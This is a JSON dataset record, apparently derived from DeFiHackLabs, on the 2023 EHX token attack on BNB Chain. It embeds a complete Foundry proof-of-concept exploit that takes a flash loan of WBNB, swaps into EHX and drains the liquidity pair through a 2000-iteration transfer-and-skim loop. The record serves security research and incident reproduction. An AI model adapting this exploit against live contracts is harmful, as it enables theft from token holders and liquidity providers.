@@ -1,0 +1,25 @@
+{
+  "id": "defihack_20231101_ehx",
+  "slug": "ehx_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "EHX",
+  "attack_date": "2023-11-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:bscscan.com/address/0xe1747a23c44f445062078e3c528c9f4c28c50a51#code#L1200",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"./../basetest.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : Unclear\n// Attacker : https://bscscan.com/address/0xddaaedcf226729def824cc5c14382c5980844d1f\n// Attack Contract : https://bscscan.com/address/0x9d0d28f7b9a9e6d55abb9e41a87df133f316c68c\n// Vulnerable Contract : https://bscscan.com/address/0xe1747a23c44f445062078e3c528c9f4c28c50a51\n// Attack Tx : https://app.blocksec.com/explorer/tx/bsc/0x8b528372b743b4b8c4eb0904c96529482653187c19e13afaa22f3ba4e08fbfbb\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0xe1747a23c44f445062078e3c528c9f4c28c50a51#code#L1200\n\n// @Analysis\n// Post-mortem :\n// Twitter Guy : https://x.com/MetaSec_xyz/status/1724691996638618086\n// Hacking God :\n\ncontract EHXExploit is Test {\n    DVM private constant DPPOracle = DVM(0xFeAFe253802b77456B4627F8c2306a9CeBb5d681);\n    Uni_Router_V2 private constant Router = Uni_Router_V2(0x10ED43C718714eb63d5aA57B78B54704E256024E);\n    Uni_Pair_V2 private constant EHX_WBNB = Uni_Pair_V2(0x3407c5398256cc242a7a22c373D9F252BaB37458);\n    IERC20 private constant WBNB = IERC20(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c);\n    IERC20 private constant EHX = IERC20(0xe1747a23C44f445062078e3C528c9F4c28C50a51);\n\n    uint256 private constant blocknumToForkFrom = 33_503_911;\n    // Value comes from raw data passed to function with selector '0x40b2f80f' (see attack tx)\n    uint256 private constant flashAmountWBNB = 5_589_328_092_301_986_679;\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", blocknumToForkFrom);\n        vm.label(address(DPPOracle), \"DPPOracle\");\n        vm.label(address(Router), \"Router\");\n        vm.label(address(EHX_WBNB), \"EHX_WBNB\");\n        vm.label(address(WBNB), \"WBNB\");\n        vm.label(address(EHX), \"EHX\");\n    }\n\n    function testExploit() public {\n        emit log_named_decimal_uint(\n            \"Exploiter WBNB balance before attack\", WBNB.balanceOf(address(this)), WBNB.decimals()\n        );\n\n        DPPOracle.flashLoan(flashAmountWBNB, 0, address(this), bytes(\"_\"));\n\n        emit log_named_decimal_uint(\n            \"Exploiter WBNB balance after attack\", WBNB.balanceOf(address(this)), WBNB.decimals()\n        );\n    }\n\n    function DPPFlashLoanCall(address sender, uint256 baseAmount, uint256 quoteAmount, bytes calldata data) external {\n        WBNB.approve(address(Router), type(uint256).max);\n        WBNBToEHX();\n        uint256 amountEHXToTransfer = EHX.balanceOf(address(this)) / (300e6);\n        uint256 i;\n        // More iterations possible\n        while (i < 2000) {\n            EHX.transfer(address(EHX_WBNB), amountEHXToTransfer);\n            EHX_WBNB.skim(address(this));\n            ++i;\n        }\n        EHX.approve(address(Router), type(uint256).max);\n        EHXToWBNB();\n        WBNB.transfer(address(DPPOracle), baseAmount);\n    }\n\n    function WBNBToEHX() private {\n        address[] memory path = new address[](2);\n        path[0] = address(WBNB);\n        path[1] = address(EHX);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            WBNB.balanceOf(address(this)), 0, path, address(this), block.timestamp + 1000\n        );\n    }\n\n    function EHXToWBNB() private {\n        address[] memory path = new address[](2);\n        path[0] = address(EHX);\n        path[1] = address(WBNB);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            EHX.balanceOf(address(this)), 0, path, address(this), block.timestamp + 1000\n        );\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2023-11/EHX_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://x.com/MetaSec_xyz/status/1724691996638618086"
+    ]
+  }
+}
